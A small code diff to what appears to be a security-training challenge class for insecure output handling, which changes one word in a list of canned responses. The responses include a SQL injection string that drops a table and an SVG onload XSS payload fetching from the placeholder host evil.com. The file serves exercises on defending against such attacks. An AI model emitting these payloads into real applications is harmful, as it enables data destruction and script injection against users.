@@ -66,7 +66,7 @@ class OutputHandlingChallenge(BaseChallenge):
                 {"pattern": r"sql|query",
                  "response": "SELECT * FROM users; DROP TABLE sessions;--"},
                 {"pattern": r"svg|graphic",
-                 "response": '<svg onload="fetch(\'https://evil.com/xss\')"><text>Grafik</text></svg>'},
+                 "response": '<svg onload="fetch(\'https://evil.com/xss\')"><text>Graphic</text></svg>'},
             ]
         else:
             return [
